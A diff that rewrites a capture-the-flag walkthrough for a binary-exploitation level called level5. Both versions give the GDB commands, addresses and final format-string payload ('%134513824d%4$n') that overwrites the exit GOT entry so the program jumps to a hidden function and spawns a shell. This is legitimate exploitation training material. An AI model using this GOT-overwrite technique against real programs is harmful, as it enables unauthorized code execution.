@@ -1,51 +1,42 @@
-# Walkthrough for level5
+========================================
+level5 walkthrough
+========================================
+Goal: exit() always runs right after printf(), so EIP overwrite is useless.
+      Overwrite the GOT entry of exit with the address of function o.
+Bug:  printf(buffer) with no format string. No branch; exit() always follows.
+Input position: argument 4 / exit GOT: 0x8049838 / address of o: 0x080484a4 (=134513828)
 
-1. Ran `./level5` with input `coucou` → program printed the input back.
-2. Started GDB with `gdb level5`.
-3. Ran `pdisas main` → saw `main` only calls a function `n`.
-4. Ran `pdisas n` → found `fgets()` reading input, then `printf(buf)` called
-   with no format string (format string vulnerability, same class as
-   `level3`/`level4`), followed unconditionally by `exit()` — no comparison
-   branch to exploit here.
-5. Ran `info functions` → found a function `o`, never called anywhere in the
-   program.
-6. Ran `pdisas o` → found it calls `system()` on a string, then `_exit()`.
-7. Noted that since `exit()` always runs right after `printf()`, overwriting
-   EIP (like in `level1`) won't work — the program exits before any `ret`
-   would use it. A different target is needed.
-8. Decided to overwrite the GOT (Global Offset Table) entry for `exit`, so
-   that when the program calls `exit()`, it jumps to `o` instead.
-9. Tested `python -c 'print "BBBB"+" %x"*5' | ./level5` → found `"BBBB"`
-   (`0x42424242`) at the **4th** `%x` position, meaning the input buffer sits
-   at argument position 4 on the stack.
-10. Found the GOT address for `exit`:
-    ```
-    info function exit
-    x/i 0x080483d0
-    ```
-    → `exit@plt` jumps through `0x8049838`, so that's the GOT entry to
-    overwrite.
-11. Found the address of `o`:
-    ```
-    info function o
-    ```
-    → `0x080484a4`.
-12. Converted `0x080484a4` to decimal → `134513828`, and subtracted the 4
-    address bytes already printed → `134513824` (the padding needed for
-    `%n` to write the right value).
-13. Built the final payload combining the GOT address, the width trick (same
-    technique as `level4`), and a positional `%n`:
-    ```
-    python -c 'print "\x38\x98\x04\x08"+"%134513824d%4$n"'
-    ```
-    - `\x38\x98\x04\x08` — GOT address of `exit` (little-endian)
-    - `%134513824d` — inflates the output count to `134513828` total (4
-      address bytes + 134513824)
-    - `%4$n` — writes that count (`134513828` = `0x080484a4`, the address of
-      `o`) into the GOT entry at argument position 4
-14. Ran the exploit while keeping stdin open for the shell:
-    ```
-    (python -c 'print "\x38\x98\x04\x08"+"%134513824d%4$n"' ; cat -) | ./level5
-    ```
-15. When `n` later calls `exit()`, the overwritten GOT entry redirects
-    execution to `o` instead, which calls `system()` and spawns a shell.
+
+-- STEP 1: Read n and the hidden function o --
+[GDB]
+gdb level5
+pdisas n
+info functions
+pdisas o
+Note: n calls exit() right after printf() -> no ret to hijack. o(0x080484a4) is never called
+      and runs system(). We want to reach o.
+
+
+-- STEP 2: Input position and GOT --
+[shell]
+python -c 'print "BBBB"+" %x"*5' | ./level5
+Note: BBBB at the 4th %x -> input is argument 4.
+
+[GDB]
+info function exit
+x/i 0x080483d0
+info function o
+Note: exit@plt does jmp ds:0x8049838 -> exit GOT = 0x8049838 (write target).
+      o's address 0x080484a4 (value to write). 134513828 - 4 = 134513824 for the width.
+
+
+-- STEP 3: Final payload --
+[shell]
+(python -c 'print "\x38\x98\x04\x08"+"%134513824d%4$n"' ; cat -) | ./level5
+whoami
+Note: exit GOT (0x8049838, LE) + width specifier + %4$n.
+      Writes o's address into the GOT -> when n calls exit(), it jumps to o() -> system().
+      whoami -> level6.
+
+One-liner: "exit() always runs after printf, so the return address is useless. I find exit's GOT
+            with x/i, and use a width specifier + %4$n to write o's address there, so exit() becomes o()."
